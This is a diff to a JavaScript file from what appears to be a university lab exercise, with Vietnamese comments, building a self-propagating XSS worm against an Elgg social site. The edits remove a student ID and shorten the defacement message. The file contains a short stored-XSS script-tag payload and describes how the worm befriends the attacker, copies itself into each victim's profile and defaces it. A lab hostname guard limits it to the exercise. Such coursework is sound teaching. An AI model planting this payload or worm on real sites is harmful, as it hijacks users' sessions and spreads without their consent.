@@ -8,14 +8,14 @@
  *
  * CƠ CHẾ (đúng yêu cầu bài tập):
  *   1. Brief Description bị giới hạn 250 ký tự nên chỉ chứa 1 thẻ script
- *      trỏ tới file này (payload ~55 ký tự) — "Payload Length Restriction Bypass".
+ *      trỏ tới file này (payload 53 ký tự) — "Payload Length Restriction Bypass".
  *   2. Khi nạn nhân mở hồ sơ có payload, trình duyệt nạn nhân tải file này
  *      từ web server bên ngoài và thực thi trong origin Elgg + phiên đăng nhập.
  *   3. Worm làm 3 việc dưới phiên nạn nhân:
  *        (a) Tự kết bạn với tài khoản tấn công (mặc định student_one, GUID 56)
  *        (b) Ghi lại đúng payload ban đầu vào Brief Description của nạn nhân
  *            -> hồ sơ nạn nhân trở thành điểm phát tán mới (tự lan truyền)
- *        (c) Đổi About me thành "Tài khoản này đã bị Hack bởi <MSV>"
+ *        (c) Đổi About me thành "Tài khoản đã bị Hack"
  *
  * GUARD AN TOÀN: nếu file bị đưa ra khỏi lab (hostname khác elgg-lab.test),
  * worm dừng ngay, không đọc token, không gửi request.
@@ -27,12 +27,11 @@
   // ====== THÔNG SỐ CỦA LAB (một nguồn sự thật cho cả worm và bộ tool) ======
   var LAB_HOST = "elgg-lab.test";                       // hostname của baseline
   var ATTACKER_GUID = 56;                               // student_one
-  var MSV = "23001913";                                 // mã sinh viên nhóm
   var WORM_URL = "http://127.0.0.1:8000/worm.js";       // web server bên ngoài
 
-  // Payload lưu trong Brief Description: 55 ký tự, an toàn dưới giới hạn 250.
+  // Payload lưu trong Brief Description: 53 ký tự, an toàn dưới giới hạn 250.
   var PAYLOAD = '<script src="' + WORM_URL + '"><\/script>';
-  var HACK_MSG = "Tài khoản này đã bị Hack bởi " + MSV;
+  var HACK_MSG = "Tài khoản đã bị Hack";
 
   // ====== GUARD: chỉ chạy trong lab ======
   if (window.location.hostname !== LAB_HOST || window.location.protocol !== "http:") {
